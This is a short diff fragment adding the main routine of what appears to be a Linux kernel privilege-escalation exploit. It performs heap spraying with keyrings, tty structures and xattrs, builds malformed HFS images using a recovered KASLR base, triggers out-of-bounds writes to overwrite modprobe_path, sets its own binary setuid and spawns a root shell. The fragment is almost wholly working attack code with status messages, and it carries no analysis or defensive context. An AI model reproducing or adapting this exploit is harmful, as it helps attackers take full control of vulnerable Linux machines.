+    id_buffer = spray_keyring(SPRAY_KEY_SIZE_INIT, 0);
+
+    spray_tty_struct(SPRAY_TTY_INITIAL);
+
+    pid = prepare_pgv_system();
+
+    prepare_pgv_pages_cross_oob();
+
+    release_keys(id_buffer, SPRAY_KEY_SIZE_INIT);
+
+    exit_child();
+
+    waitpid(pid, &status, 0);
+
+    printf("[+] Waitpid status %d\n", status);
+
+/* LPE part */
+
+    prepare_filesystem(hack_hfs_modprobe_one, "/tmp/malformed_mod_1.raw", kaslr_base_recovered);
+
+    qemu_mount_oracle("/tmp/malformed_mod_1.raw", "/dev/loop2", "/tmp/mnt1/");
+
+    prepare_filesystem(hack_hfs_modprobe_two, "/tmp/malformed_mod_2.raw", kaslr_base_recovered);
+
+    qemu_mount_oracle("/tmp/malformed_mod_2.raw", "/dev/loop3", "/tmp/mnt2/");
+
+    unshare_setup_xattr(getuid(), getgid());
+
+    printf("UID: %d, GID: %d\n", getuid(), getgid());
+
+    prepare_tmpfs();
+
+    spray_xattr();  
+
+     trigger_oob_xattr();
+
+    check_for_modprobe_overwrite_one(); 
+
+    spray_xattr_two();
+
+    trigger_oob_xattr_two();
+
+    check_for_modprobe_overwrite_two(); 
+
+    set_myself_suid(path);
+
+    printf("[+] Escalating privileges\n");
+
+    sem_post(sem_pop_shell);
+    wait(NULL);
+    sleep(0x100000);    
+}
+```
